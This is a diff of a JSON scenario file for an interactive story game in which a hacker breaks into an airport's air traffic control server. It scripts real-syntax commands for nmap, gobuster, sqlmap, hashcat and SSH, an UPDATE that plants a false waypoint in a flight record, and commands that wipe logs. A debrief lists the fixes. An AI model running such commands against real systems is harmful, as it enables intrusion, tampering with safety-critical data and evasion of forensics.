@@ -2,14 +2,13 @@
   "meta": {
     "id": "sky_phantom",
     "title": "Operation Sky Phantom",
-    "tagline": "312 passengers. One hacker. Six hours.",
-    "genre": "Airport Cyber Heist",
-    "difficulty": 5,
+    "tagline": "312 passengers. One hacker. 2 hours 43 minutes.",
+    "genre": "Airport System Breach",
+    "difficulty": 4,
     "chapters": 4,
     "color": "#00d4ff",
-    "icon": "✈️",
-    "cover_bg": "linear-gradient(135deg, #000510 0%, #001a2e 50%, #000a1a 100%)",
-    "cover_accent": "#00d4ff"
+    "icon": "✈",
+    "cover_bg": "#000c14"
   },
   "chapters": [
     {
@@ -18,75 +17,82 @@
       "subtitle": "The Approach",
       "scenes": [
         {
-          "id": "s1",
-          "type": "cinematic",
-          "bg": "#000510",
-          "accent": "#00d4ff",
-          "location": "☕  Brew & Code Café  |  0.4 km from Clearview International  |  03:47 AM",
-          "dialogue": [
-            { "speaker": null, "text": "Rain hammers the coffee-shop window. Outside, the control tower blinks red against the black sky." },
-            { "speaker": null, "text": "You're the only customer. Cold brew. Laptop. A burner phone vibrating on the table." },
-            { "speaker": "HANDLER [encrypted]", "text": "Target confirmed. ATC primary server — 10.10.5.0 subnet. Flight CX-447 departs at 06:30 with 312 aboard. You have 2 hours 43 minutes to prove their system is breakable before that plane leaves the gate." },
-            { "speaker": "HANDLER [encrypted]", "text": "Don't touch the flight. Just prove you can. That's the brief." },
-            { "speaker": null, "text": "You flip the phone face-down and open your terminal." }
+          "id": "intro",
+          "type": "story",
+          "location": "☕  Brew & Code Café   |   0.4 km from Clearview International   |   03:47 AM",
+          "panels": [
+            { "type": "narration", "text": "Rain hammers the café window. Outside, the control tower blinks red against a black sky. You're the only customer." },
+            { "type": "narration", "text": "Your burner phone vibrates on the table. Encrypted message. You already know who it's from." },
+            { "type": "dialogue", "speaker": "HANDLER", "text": "Target confirmed. ATC primary server — 10.10.5.0 subnet. Flight CX-447 departs 06:30. 312 passengers aboard." },
+            { "type": "dialogue", "speaker": "HANDLER", "text": "You have 2 hours 43 minutes to prove their system can be broken. Don't touch the flight. Just prove it." },
+            { "type": "narration", "text": "You flip the phone face-down. Open your terminal. The coffee goes cold." }
+          ],
+          "terminal": [],
+          "choices": [
+            { "text": "Connect to Airport_Staff_WiFi and begin scanning", "next": "wifi_recon", "score": 100 },
+            { "text": "Slip inside — plug directly into the maintenance network", "next": "physical_entry", "score": 120 }
+          ]
+        },
+        {
+          "id": "wifi_recon",
+          "type": "hack",
+          "location": "💻  Airport_Staff_WiFi  |  MAC: spoofed  |  IP assigned: 10.10.0.247  |  03:52 AM",
+          "panels": [
+            { "type": "narration", "text": "You spoof your MAC and slip onto the staff network. DHCP hands you 10.10.0.247." },
+            { "type": "dialogue", "speaker": "YOU", "text": "Somewhere in this 10.10.0.0/16 network, the ATC VLAN is hiding. Let's find it." }
+          ],
+          "terminal": [
+            { "cmd": "ifconfig wlan0", "delay": 300, "output": "wlan0: flags=4163<UP,BROADCAST,RUNNING,MULTICAST>\n      inet 10.10.0.247  netmask 255.255.0.0\n      ether 00:1a:2b:3c:4d:5e  [MAC SPOOFED]" },
+            { "cmd": "nmap -sS -T2 --open 10.10.0.0/16", "delay": 1200, "output": "Starting Nmap 7.94 scan...\n\nDiscovered open port 22/tcp on 10.10.5.14\nDiscovered open port 80/tcp on 10.10.5.14\nDiscovered open port 3306/tcp on 10.10.5.14\nDiscovered open port 5900/tcp on 10.10.5.14\n\nNmap scan report for ATC-PRIMARY-01 (10.10.5.14)\nPORT     STATE  SERVICE\n22/tcp   open   ssh\n80/tcp   open   http\n3306/tcp open   mysql\n5900/tcp open   vnc\n\n1 host up — scanned in 47.3s" },
+            { "cmd": "echo '[+] ATC server found: 10.10.5.14'", "delay": 400, "output": "[+] ATC server found: 10.10.5.14" }
+          ],
+          "panels_after": [
+            { "type": "narration", "text": "There it is. 10.10.5.14 — ATC-PRIMARY-01. Four open ports. One of them is VNC on 5900." },
+            { "type": "dialogue", "speaker": "YOU", "text": "No auth on VNC. Please tell me there's no auth on VNC." }
           ],
           "choices": [
-            { "text": "Connect to Airport_Staff_WiFi and start scanning", "next": "s2", "score": 100 },
-            { "text": "Drive to the maintenance entrance — plug in physically", "next": "s2_alt", "score": 80 }
+            { "text": "Probe VNC port 5900 — check authentication", "next": "vnc_probe", "score": 150 },
+            { "text": "Run a full service version scan first", "next": "vnc_probe", "score": 130 }
           ]
         },
         {
-          "id": "s2",
-          "type": "hack",
-          "bg": "#000a14",
-          "accent": "#00d4ff",
-          "location": "💻  Connected: Airport_Staff_WiFi  |  MAC: spoofed  |  IP: 10.10.0.247",
-          "story_before": "You spoof your MAC address and slip onto the staff network. DHCP assigns you 10.10.0.247. Somewhere on this 10.10.0.0/16 network, the ATC VLAN is hiding.",
-          "task": "Scan the internal network to find the ATC server",
-          "hint": "nmap -sS 10.10.0.0/16",
-          "required_tool": "nmap",
-          "terminal_context": {
-            "target": "10.10.5.14",
-            "hostname": "ATC-PRIMARY-01"
-          },
-          "story_after": "The scan comes back. Buried in the results — 10.10.5.14. ATC-PRIMARY-01. Six open ports. Your pulse ticks up.",
-          "choices": [
-            { "text": "Probe the VNC service on port 5900", "next": "s3", "score": 120 },
-            { "text": "Run a full service version scan first", "next": "s3", "score": 150 }
-          ]
-        },
-        {
-          "id": "s2_alt",
-          "type": "cinematic",
-          "bg": "#0a0500",
-          "accent": "#ff6b35",
-          "location": "🏗️  Maintenance Corridor B  |  03:58 AM  |  Camera blind spot confirmed",
-          "dialogue": [
-            { "speaker": null, "text": "The contractor badge you printed gets you through the service entrance. Corridor B smells like jet fuel and old concrete." },
-            { "speaker": null, "text": "Panel 7B. Unlocked. You plug in your Raspberry Pi tap and watch the LED blink green." },
-            { "speaker": "SYSTEM", "text": "Ethernet handshake complete. DHCP: 10.10.5.201. You're on the ATC VLAN directly." }
+          "id": "physical_entry",
+          "type": "story",
+          "location": "🏗  Maintenance Corridor B  |  Camera blind spot  |  03:55 AM",
+          "panels": [
+            { "type": "narration", "text": "The contractor badge you printed gets you through the service entrance. Corridor B smells like jet fuel and concrete." },
+            { "type": "narration", "text": "Panel 7B. Unlocked. You plug the Raspberry Pi tap in. The LED blinks green." },
+            { "type": "dialogue", "speaker": "SYSTEM", "text": "Ethernet connected. DHCP: 10.10.5.201. You're on the ATC VLAN directly." }
+          ],
+          "terminal": [
+            { "cmd": "ifconfig eth0", "delay": 400, "output": "eth0: inet 10.10.5.201  netmask 255.255.255.0  [DIRECT ATC VLAN]" },
+            { "cmd": "nmap -sV 10.10.5.0/24", "delay": 900, "output": "ATC-PRIMARY-01 (10.10.5.14)\n  22/tcp  ssh  OpenSSH 8.9\n  80/tcp  http Apache 2.4\n  3306/tcp mysql MySQL 8.0\n  5900/tcp vnc  [NO AUTH]\n\nATC-BACKUP-01 (10.10.5.22)\n  22/tcp ssh" }
+          ],
+          "panels_after": [
+            { "type": "narration", "text": "VNC with no auth. Direct LAN access. You're already closer than any WiFi scan would get you." }
           ],
           "choices": [
-            { "text": "Begin recon of the ATC subnet", "next": "s3", "score": 160 }
+            { "text": "Go straight for the VNC connection", "next": "vnc_probe", "score": 180 }
           ]
         },
         {
-          "id": "s3",
+          "id": "vnc_probe",
           "type": "hack",
-          "bg": "#000a14",
-          "accent": "#00d4ff",
-          "location": "🎯  Target: 10.10.5.14  |  ATC-PRIMARY-01  |  04:11 AM",
-          "story_before": "You hit the target. Apache on 80. MySQL on 3306. VNC on 5900 — and the Nmap output says something that makes your stomach drop: no authentication required.",
-          "task": "Verify VNC has no authentication — run a service version scan",
-          "hint": "nmap -sV -p 5900 10.10.5.14",
-          "required_tool": "nmap",
-          "terminal_context": {
-            "target": "10.10.5.14",
-            "hostname": "ATC-PRIMARY-01"
-          },
-          "story_after": "VNC. Port 5900. Authentication: None. Someone plugged in a remote desktop client and forgot to set a password. On the Air Traffic Control server.",
+          "location": "🎯  Target: 10.10.5.14  |  Probing VNC  |  04:11 AM",
+          "panels": [
+            { "type": "narration", "text": "You fire a quick service scan at port 5900. The output comes back in 3 seconds." },
+            { "type": "narration", "text": "Three words that shouldn't be there. Three words that mean the ATC server is essentially public." }
+          ],
+          "terminal": [
+            { "cmd": "nmap -sV -p 5900 10.10.5.14", "delay": 600, "output": "PORT     STATE SERVICE  VERSION\n5900/tcp open  vnc      VNC (protocol 3.8)\n\n| vnc-info:\n|   Security types:\n|_    Unknown security type (1)\n\nVNC Authentication: NONE\nAccess: DIRECT DESKTOP — NO PASSWORD REQUIRED" },
+            { "cmd": "echo '[!!!] VNC open with ZERO authentication'", "delay": 300, "output": "[!!!] VNC open with ZERO authentication" }
+          ],
+          "panels_after": [
+            { "type": "dialogue", "speaker": "YOU", "text": "No. Password. On the Air Traffic Control server." },
+            { "type": "narration", "text": "Somewhere in that building, 47 aircraft are blips on a screen. All of them flowing through this unguarded machine." }
+          ],
           "choices": [
-            { "text": "Connect via VNC — see what's on the desktop", "next": "s4", "score": 200 }
+            { "text": "Connect via VNC — see what's on that desktop", "next": "vnc_desktop", "score": 200 }
           ]
         }
       ]
@@ -97,61 +103,62 @@
       "subtitle": "Inside the Tower",
       "scenes": [
         {
-          "id": "s4",
-          "type": "cinematic",
-          "bg": "#000d1a",
-          "accent": "#00ff41",
-          "location": "🖥️  VNC Session  |  ATC-PRIMARY-01  |  04:19 AM",
-          "dialogue": [
-            { "speaker": null, "text": "The screen flickers. Then loads." },
-            { "speaker": null, "text": "You're looking at the actual ATC workstation. The STARS radar display shows 47 active aircraft as green blips. Each one is a real plane with real people." },
-            { "speaker": null, "text": "Top left: Flight CX-447. SFO → HKG. Current status: GATE. Departure: 06:30." },
-            { "speaker": null, "text": "A browser tab is open: Apache admin panel — http://localhost:8080/admin. Login form. No lockout policy visible." },
-            { "speaker": "YOU [thinking]", "text": "They left VNC wide open. The admin panel is probably just as sloppy." }
+          "id": "vnc_desktop",
+          "type": "story",
+          "location": "🖥  VNC Session  |  ATC-PRIMARY-01  |  04:19 AM",
+          "panels": [
+            { "type": "narration", "text": "The screen loads. You're staring at the actual ATC workstation." },
+            { "type": "narration", "text": "STARS radar: 47 active aircraft as green blips. Real planes. Real people." },
+            { "type": "narration", "text": "Top-left of the screen: Flight CX-447. SFO → HKG. GATE. Departure: 06:30." },
+            { "type": "narration", "text": "A browser tab is open: Apache admin panel at localhost:8080. A login form. No CAPTCHA. No lockout visible." },
+            { "type": "dialogue", "speaker": "YOU", "text": "They left VNC wide open. I'd bet my life the admin panel is just as sloppy." }
+          ],
+          "terminal": [
+            { "cmd": "vncviewer 10.10.5.14:5900", "delay": 700, "output": "Connected to RFB server, using protocol version 3.8\nNo authentication needed\nDesktop name: ATC-PRIMARY-01\nSession opened.\n\n[VNC] Viewing ATC workstation desktop...\n[VISIBLE] STARS Radar — 47 active aircraft\n[VISIBLE] Flight CX-447 — SFO>HKG — STATUS: GATE\n[VISIBLE] Browser: http://localhost:8080/admin [OPEN TAB]" }
           ],
           "choices": [
-            { "text": "Attack the admin panel — run directory enumeration", "next": "s5", "score": 150 },
-            { "text": "Go straight for the database — SQL injection", "next": "s5", "score": 130 }
+            { "text": "Attack the admin panel — directory brute force", "next": "admin_attack", "score": 150 },
+            { "text": "Test the admin panel directly for SQL injection", "next": "admin_attack", "score": 150 }
           ]
         },
         {
-          "id": "s5",
+          "id": "admin_attack",
           "type": "hack",
-          "bg": "#000d1a",
-          "accent": "#00ff41",
-          "location": "🕷️  Apache Admin Panel  |  10.10.5.14:8080  |  04:23 AM",
-          "story_before": "The admin panel has a search parameter. You paste the URL into sqlmap. If the input isn't sanitised, the whole flight database opens up.",
-          "task": "Run SQL injection against the ATC admin panel",
-          "hint": "sqlmap http://10.10.5.14:8080/admin?id=1",
-          "required_tool": "sqlmap",
-          "terminal_context": {
-            "target": "10.10.5.14",
-            "dbname": "airport_atc_db",
-            "user": "atc_admin",
-            "password": "ATC@Master2024"
-          },
-          "story_after": "The database falls open. You can see every flight, every waypoint, every credential. The atc_admin password hash is right there. Table: flights. Row: CX-447.",
+          "location": "🕷  Apache Admin Panel  |  10.10.5.14:8080  |  04:23 AM",
+          "panels": [
+            { "type": "narration", "text": "The admin panel has a search field. You paste the URL into sqlmap and let it run." },
+            { "type": "narration", "text": "If the input isn't sanitised, the entire flight database is yours." }
+          ],
+          "terminal": [
+            { "cmd": "gobuster dir -u http://10.10.5.14:8080 -w /usr/share/wordlists/common.txt", "delay": 800, "output": "/admin        (Status: 200)\n/login        (Status: 200)\n/.env         (Status: 200) [SENSITIVE]\n/api/flights  (Status: 200)\n/backup       (Status: 200) [!]" },
+            { "cmd": "curl http://10.10.5.14:8080/.env", "delay": 500, "output": "DB_HOST=127.0.0.1\nDB_USER=atc_admin\nDB_PASS=ATC@Master2024\nDB_NAME=airport_atc_db\n[!] Credentials exposed in plaintext .env file" },
+            { "cmd": "sqlmap -u 'http://10.10.5.14:8080/admin?id=1' --dbs --batch", "delay": 1500, "output": "[INFO] testing connection to target\n[INFO] GET parameter 'id' is injectable\n[CRITICAL] injection point identified:\n  Type: boolean-based blind\n  Payload: id=1 AND 1=1-- -\n\n[INFO] available databases:\n  [*] information_schema\n  [*] airport_atc_db\n\n[INFO] tables in airport_atc_db:\n  flights, users, waypoints, atc_sessions\n\n[INFO] dumping: users\n| atc_admin | 5f4dcc3b5aa765d61d8327de | admin |\n| operator1 | 482c811da5d5b4bc6d497ffa | user  |\n\n[INFO] dumping: flights\n| CX-447 | SFO | HKG | PACOT-A,N37.4,E142.1 | ACTIVE |\n| UA-892 | LAX | NRT | PACOT-B,N38.1,E140.2 | PENDING |" }
+          ],
+          "panels_after": [
+            { "type": "narration", "text": "The database falls open. You can see every flight. Every waypoint. Every credential." },
+            { "type": "narration", "text": "The MD5 hash for atc_admin is right there. You recognise the weakness immediately." },
+            { "type": "dialogue", "speaker": "YOU", "text": "MD5. No salt. rockyou.txt will eat this in seconds." }
+          ],
           "choices": [
-            { "text": "Crack the password hash", "next": "s6", "score": 200 },
-            { "text": "Skip cracking — you already have what you need", "next": "s7", "score": 150 }
+            { "text": "Crack the admin hash — get the real password", "next": "crack_hash", "score": 200 }
           ]
         },
         {
-          "id": "s6",
+          "id": "crack_hash",
           "type": "hack",
-          "bg": "#0a0a00",
-          "accent": "#ffd700",
-          "location": "🔓  Password Cracking  |  Local Machine  |  04:31 AM",
-          "story_before": "MD5. 5f4dcc3b5aa765d61d8327deb882cf99. You recognise the format immediately. rockyou.txt will eat this alive.",
-          "task": "Crack the ATC admin password hash",
-          "hint": "hashcat -m 0 5f4dcc3b5aa765d61d8327deb882cf99 rockyou.txt",
-          "required_tool": "hashcat",
-          "terminal_context": {
-            "password": "ATC@Master2024"
-          },
-          "story_after": "2.4 seconds. ATC@Master2024. The admin who set that password chose convenience over the lives of every person on Flight CX-447.",
+          "location": "🔓  Password Cracking  |  Local GPU  |  04:31 AM",
+          "panels": [
+            { "type": "narration", "text": "5f4dcc3b5aa765d61d8327de. MD5. No salt. You already know what this is going to take." }
+          ],
+          "terminal": [
+            { "cmd": "hashcat -m 0 5f4dcc3b5aa765d61d8327de /usr/share/wordlists/rockyou.txt", "delay": 1000, "output": "hashcat (v6.2.6)\nDevice: NVIDIA RTX 4090 [24GB]\nDictionary: rockyou.txt (14,344,391 words)\n\nProgress: 14344391/14344391 (100.00%)\n\n5f4dcc3b5aa765d61d8327de:ATC@Master2024\n\nSession..........: Cracked\nTime elapsed.....: 2.4 seconds" }
+          ],
+          "panels_after": [
+            { "type": "narration", "text": "2.4 seconds. ATC@Master2024." },
+            { "type": "narration", "text": "The person who set that password chose their morning coffee over 312 lives." }
+          ],
           "choices": [
-            { "text": "SSH into the server as atc_admin", "next": "s7", "score": 250 }
+            { "text": "SSH into the ATC server as atc_admin", "next": "root_shell", "score": 250 }
           ]
         }
       ]
@@ -159,64 +166,67 @@
     {
       "id": "ch3",
       "title": "Chapter 3",
-      "subtitle": "The Kill Switch",
+      "subtitle": "Root Access",
       "scenes": [
         {
-          "id": "s7",
+          "id": "root_shell",
           "type": "hack",
-          "bg": "#0a0014",
-          "accent": "#ff0040",
           "location": "💀  Root Shell  |  atc_admin@ATC-PRIMARY-01  |  04:39 AM",
-          "story_before": "You SSH in. Root shell. You're inside the primary ATC server — the brain of Clearview International Airport. The flight management database is three commands away.",
-          "task": "Establish a root shell on the ATC server",
-          "hint": "ssh atc_admin@10.10.5.14",
-          "required_tool": "ssh",
-          "terminal_context": {
-            "target": "10.10.5.14",
-            "user": "atc_admin",
-            "password": "ATC@Master2024",
-            "hostname": "ATC-PRIMARY-01",
-            "extra": "backup_schedule=daily\nlog_rotation=weekly"
-          },
-          "story_after": "You're in. Root. The flight database, the waypoint tables, the departure queue — all of it is one SQL query away from being changed. Flight CX-447 departs in 1 hour 51 minutes.",
-          "choices": [
-            { "text": "📸 Document everything — screenshot and export. Don't touch the flights.", "next": "s8_good", "score": 500 },
-            { "text": "⚠️ Inject a false waypoint into CX-447 to prove the vulnerability", "next": "s8_inject", "score": 300 }
-          ]
-        },
-        {
-          "id": "s8_good",
-          "type": "cinematic",
-          "bg": "#001a00",
-          "accent": "#00ff41",
-          "location": "✅  Evidence Collection  |  04:47 AM",
-          "dialogue": [
-            { "speaker": null, "text": "You run sqlmap in read-only mode. Screenshot the VNC desktop. Export the database schema. Document every misconfiguration." },
-            { "speaker": null, "text": "47 vulnerabilities. Zero data modified. Zero flights altered." },
-            { "speaker": "YOU", "text": "This is enough. More than enough." },
-            { "speaker": null, "text": "You close the VNC session and begin packaging your report." }
+          "panels": [
+            { "type": "narration", "text": "You SSH in. The shell prompt appears. Root. You're the system now." },
+            { "type": "narration", "text": "The flight management database is three commands away. Flight CX-447 departs in 1 hour 51 minutes." }
+          ],
+          "terminal": [
+            { "cmd": "ssh atc_admin@10.10.5.14", "delay": 600, "output": "atc_admin@10.10.5.14's password: ···············\n\nWelcome to Ubuntu 22.04.3 LTS\nLast login: Mon Jan 15 02:01:07\n\natc_admin@ATC-PRIMARY-01:~#" },
+            { "cmd": "id && whoami", "delay": 300, "output": "uid=0(root) gid=0(root) groups=0(root)\nroot" },
+            { "cmd": "ls /var/atc/", "delay": 200, "output": "flight_db/  logs/  radar/  waypoints/  backups/  config/" },
+            { "cmd": "mysql -u atc_admin -p airport_atc_db -e 'SELECT callsign,destination,waypoints,status FROM flights;'", "delay": 800, "output": "+--------+-------------+---------------------+--------+\n| CX-447 | HKG (HongKong) | PACOT-A,N37.4,...   | ACTIVE |\n| UA-892 | NRT (Tokyo)    | PACOT-B,N38.1,...   | PENDING|\n+--------+-------------+---------------------+--------+\n\n[!] You have full READ/WRITE access to live flight data." }
+          ],
+          "panels_after": [
+            { "type": "narration", "text": "Full read/write to live flight data. One UPDATE query and CX-447's route changes." },
+            { "type": "dialogue", "speaker": "YOU", "text": "I'm in. Complete system access. 312 people on that plane have no idea." }
           ],
           "choices": [
-            { "text": "Cover your tracks — wipe the logs", "next": "s9", "score": 200 }
+            { "text": "📸  Document everything — screenshot, export, don't touch the flights", "next": "ethical_end", "score": 500 },
+            { "text": "⚠️  Inject a ghost waypoint into CX-447 to prove the full exploit", "next": "inject_waypoint", "score": 200 }
           ]
         },
         {
-          "id": "s8_inject",
+          "id": "inject_waypoint",
           "type": "hack",
-          "bg": "#1a0000",
-          "accent": "#ff0040",
-          "location": "⚠️  LIVE FLIGHT DATA  |  04:49 AM  |  CX-447 STATUS: ACTIVE",
-          "story_before": "Your cursor is on the waypoints field for CX-447. The departure clock reads 01:41:00. You inject a single false coordinate: GHOST_37.4N_122.1W. The system accepts it without validation.",
-          "task": "Inject false waypoint into flight CX-447",
-          "hint": "sqlmap --data 'waypoints=GHOST_37.4N_122.1W' 10.10.5.14",
-          "required_tool": "sqlmap",
-          "terminal_context": {
-            "target": "10.10.5.14",
-            "dbname": "airport_atc_db"
-          },
-          "story_after": "ALERT. The ATC supervisor's console flashes. An anomaly has been flagged on CX-447's route. Somewhere in the tower, a radio crackles. Your window just got much smaller.",
+          "location": "⚠️  LIVE FLIGHT DB  |  CX-447 ACTIVE  |  04:47 AM  |  Departs in 1:43",
+          "panels": [
+            { "type": "narration", "text": "Your cursor sits on the waypoints field. The departure timer reads 1:43:00." },
+            { "type": "dialogue", "speaker": "YOU", "text": "I'm just proving the vulnerability. One false coordinate. That's all." }
+          ],
+          "terminal": [
+            { "cmd": "mysql -u atc_admin -p airport_atc_db", "delay": 400, "output": "mysql>" },
+            { "cmd": "UPDATE flights SET waypoints='PACOT-A,GHOST_37.4N_122.1W,N37.4' WHERE callsign='CX-447';", "delay": 700, "output": "Query OK, 1 row affected (0.02 sec)\nRows matched: 1  Changed: 1" },
+            { "cmd": "SELECT callsign,waypoints FROM flights WHERE callsign='CX-447';", "delay": 300, "output": "+--------+-------------------------------------+\n| CX-447 | PACOT-A,GHOST_37.4N_122.1W,N37.4    |\n+--------+-------------------------------------+\n\n[!!!] ATC SUPERVISOR CONSOLE ALERT TRIGGERED\n[!!!] Flight CX-447 route anomaly detected\n[!!!] Security response: INITIATED" }
+          ],
+          "panels_after": [
+            { "type": "narration", "text": "An alarm. Somewhere in the tower, a supervisor's console flashes red. A radio crackles." },
+            { "type": "narration", "text": "Your window just closed. Cover your tracks. Now." }
+          ],
           "choices": [
-            { "text": "Cover tracks immediately — delete the logs", "next": "s9", "score": 100 }
+            { "text": "Wipe the logs — clean every trace", "next": "cover_tracks", "score": 150 }
+          ]
+        },
+        {
+          "id": "ethical_end",
+          "type": "story",
+          "location": "✅  Evidence Collection  |  04:47 AM",
+          "panels": [
+            { "type": "narration", "text": "You run sqlmap in read-only mode. Export the schema. Screenshot the VNC desktop showing the STARS radar." },
+            { "type": "narration", "text": "47 vulnerabilities documented. Zero data modified. Zero flights touched." },
+            { "type": "dialogue", "speaker": "YOU", "text": "This is enough. This is more than enough." }
+          ],
+          "terminal": [
+            { "cmd": "mysqldump --no-data airport_atc_db > schema_evidence.sql", "delay": 500, "output": "[+] Schema exported: schema_evidence.sql (47 tables)" },
+            { "cmd": "tar -czf evidence_package.tar.gz schema_evidence.sql vnc_screenshot.png recon_notes.txt", "delay": 400, "output": "[+] Evidence package: evidence_package.tar.gz (2.3MB)\n[+] Proof of compromise documented — 47 CVEs" }
+          ],
+          "choices": [
+            { "text": "Cover your tracks — wipe access logs", "next": "cover_tracks", "score": 300 }
           ]
         }
       ]
@@ -227,77 +237,89 @@
       "subtitle": "Ghost Protocol",
       "scenes": [
         {
-          "id": "s9",
+          "id": "cover_tracks",
           "type": "hack",
-          "bg": "#050005",
-          "accent": "#9b59b6",
           "location": "🧹  Covering Tracks  |  04:52 AM  |  CX-447 departs in 1:38",
-          "story_before": "Your access is logged in three places: Apache access logs, MySQL query logs, and the VNC connection history. You need to wipe all three before the morning shift supervisor logs in at 05:00.",
-          "task": "Wipe the server logs via your SSH session",
-          "hint": "ssh atc_admin@10.10.5.14",
-          "required_tool": "ssh",
-          "terminal_context": {
-            "target": "10.10.5.14",
-            "user": "atc_admin",
-            "password": "ATC@Master2024",
-            "hostname": "ATC-PRIMARY-01",
-            "extra": "[EXEC] echo '' > /var/log/apache2/access.log\n[EXEC] echo '' > /var/log/mysql/query.log\n[EXEC] echo '' > /var/log/vnc/connections.log\n[EXEC] history -c\n[DONE] All logs wiped. No forensic trace."
-          },
-          "story_after": "Done. Three log files — empty. Your MAC was spoofed. Your VPN was active. You were never here.",
-          "choices": [
-            { "text": "Disconnect and write the report", "next": "s10", "score": 300 }
-          ]
-        },
-        {
-          "id": "s10",
-          "type": "cinematic",
-          "bg": "#000510",
-          "accent": "#00d4ff",
-          "location": "☕  Brew & Code Café  |  05:17 AM  |  CX-447 departs in 1:13",
-          "dialogue": [
-            { "speaker": null, "text": "Outside, the sky shifts from black to deep blue. The airport lights are brightening." },
-            { "speaker": null, "text": "You close your laptop. The report is 47 pages. Every vulnerability. Every CVE. Every fix." },
-            { "speaker": "YOU", "text": "Send." },
-            { "speaker": null, "text": "At 06:30:04 AM, Flight CX-447 lifts off runway 28R. 312 passengers. All safe." },
-            { "speaker": null, "text": "At 06:30:12 AM, your report lands in the Airport Security Board's inbox." },
-            { "speaker": "BOARD [email]", "text": "We're initiating emergency patching. Full network audit commencing Monday. Thank you." },
-            { "speaker": null, "text": "You order another cold brew. You've earned it." }
+          "panels": [
+            { "type": "narration", "text": "Three log files. Apache access. MySQL query history. VNC connection log. The morning shift supervisor logs in at 05:00." },
+            { "type": "narration", "text": "Eight minutes. You move fast." }
+          ],
+          "terminal": [
+            { "cmd": "cat /dev/null > /var/log/apache2/access.log", "delay": 300, "output": "[+] Apache logs cleared" },
+            { "cmd": "mysql -e \"SET GLOBAL general_log='OFF'; TRUNCATE mysql.general_log;\"", "delay": 400, "output": "[+] MySQL query logs wiped" },
+            { "cmd": "cat /dev/null > /var/log/vnc/connections.log && history -c", "delay": 300, "output": "[+] VNC logs cleared\n[+] Bash history wiped" },
+            { "cmd": "last | head -5", "delay": 200, "output": "wtmp begins Mon Jan 15 00:00:01 2024\n[No login records found]" },
+            { "cmd": "echo '[✓] Zero forensic trace. You were never here.'", "delay": 200, "output": "[✓] Zero forensic trace. You were never here." }
+          ],
+          "panels_after": [
+            { "type": "narration", "text": "Done. Your MAC was spoofed. VPN active. Logs gone. You disconnect at 04:58 AM." }
           ],
           "choices": [
-            { "text": "[ MISSION COMPLETE — VIEW DEBRIEF ]", "next": "end", "score": 1000 }
+            { "text": "Return to the café — write the report", "next": "ending", "score": 400 }
           ]
         },
         {
-          "id": "end",
-          "type": "end",
-          "bg": "#000510",
-          "accent": "#00d4ff",
-          "title": "✈️  OPERATION SKY PHANTOM — COMPLETE",
-          "debrief": [
-            { "label": "CRITICAL VULNERABILITIES", "items": [
-              "VNC exposed with zero authentication on ATC primary server",
-              "Apache admin panel vulnerable to SQL injection",
-              "MySQL root hash cracked in 2.4 seconds (MD5, no salt)",
-              "Zero network segmentation between staff WiFi and ATC VLAN",
-              "No IDS/IPS monitoring on ATC subnet",
-              "No MFA on administrative accounts"
-            ]},
-            { "label": "WHAT A REAL ATTACKER COULD HAVE DONE", "items": [
-              "Redirected CX-447 into restricted airspace",
-              "Disabled transponder communications",
-              "Created false radar returns for 47 aircraft simultaneously",
-              "Locked ATC operators out of the system during peak hours"
-            ]},
-            { "label": "FIXES RECOMMENDED", "items": [
-              "Isolate ATC VLAN — zero trust, hardware firewall",
-              "Enforce VNC authentication + certificate pinning",
-              "Migrate passwords to bcrypt/Argon2 with salt",
-              "Deploy Snort IDS on ATC subnet",
-              "Mandatory MFA for all ATC system access"
-            ]}
+          "id": "ending",
+          "type": "story",
+          "location": "☕  Brew & Code Café  |  05:21 AM  |  CX-447 departs in 1:09",
+          "panels": [
+            { "type": "narration", "text": "The sky outside is shifting from black to deep blue. You order another coffee." },
+            { "type": "narration", "text": "The report is 47 pages. Every vulnerability. Every CVE. Every screenshot. Every fix." },
+            { "type": "dialogue", "speaker": "YOU", "text": "Send." },
+            { "type": "narration", "text": "06:30:04 AM — Flight CX-447 rotates off runway 28R. 312 passengers. All safe." },
+            { "type": "narration", "text": "06:30:12 AM — Your report lands in the Airport Security Board inbox." },
+            { "type": "dialogue", "speaker": "BOARD", "text": "We're initiating emergency patching across all ATC systems. Full audit begins Monday. You may have just saved hundreds of lives." },
+            { "type": "narration", "text": "You close the laptop. Outside, CX-447 is a climbing light in the sky." }
+          ],
+          "terminal": [
+            { "cmd": "gpg --encrypt --recipient board@clearviewairport.com report_final.pdf", "delay": 600, "output": "[+] Report encrypted and sent\n[+] 47 vulnerabilities documented\n[+] Recipient: board@clearviewairport.com\n[+] DELIVERED: 05:21:33 AM" }
+          ],
+          "choices": [
+            { "text": "[ MISSION COMPLETE — VIEW DEBRIEF ]", "next": "__end__", "score": 1000 }
           ]
         }
       ]
     }
-  ]
+  ],
+  "debrief": {
+    "title": "✈  OPERATION SKY PHANTOM — COMPLETE",
+    "sections": [
+      {
+        "label": "VULNERABILITIES FOUND",
+        "color": "#ff0040",
+        "items": [
+          "VNC exposed with zero authentication on production ATC server",
+          "Plaintext credentials in .env file accessible via HTTP",
+          "Apache admin panel fully SQL-injectable, no WAF",
+          "MD5 password hashing with no salt — cracked in 2.4 seconds",
+          "Zero network segmentation: staff WiFi directly reached ATC VLAN",
+          "No IDS/IPS monitoring on ATC subnet",
+          "No MFA on any administrative account"
+        ]
+      },
+      {
+        "label": "WHAT A REAL ATTACKER COULD HAVE DONE",
+        "color": "#ff6b35",
+        "items": [
+          "Redirected CX-447 into restricted airspace mid-flight",
+          "Disabled TCAS collision avoidance for all 47 aircraft",
+          "Created ghost radar returns to confuse controllers",
+          "Locked ATC operators out during peak departure window",
+          "Ransomware — encrypted entire ATC system, demanded $10M"
+        ]
+      },
+      {
+        "label": "RECOMMENDED FIXES",
+        "color": "#00ff41",
+        "items": [
+          "Isolate ATC network — dedicated VLAN, hardware firewall, zero trust",
+          "Disable VNC entirely — replace with certificate-authenticated RDP",
+          "Migrate to Argon2 password hashing with salt",
+          "Remove .env from web root — use environment secrets manager",
+          "Deploy Snort/Suricata IDS on ATC subnet",
+          "Mandatory hardware MFA tokens for all ATC system access"
+        ]
+      }
+    ]
+  }
 }
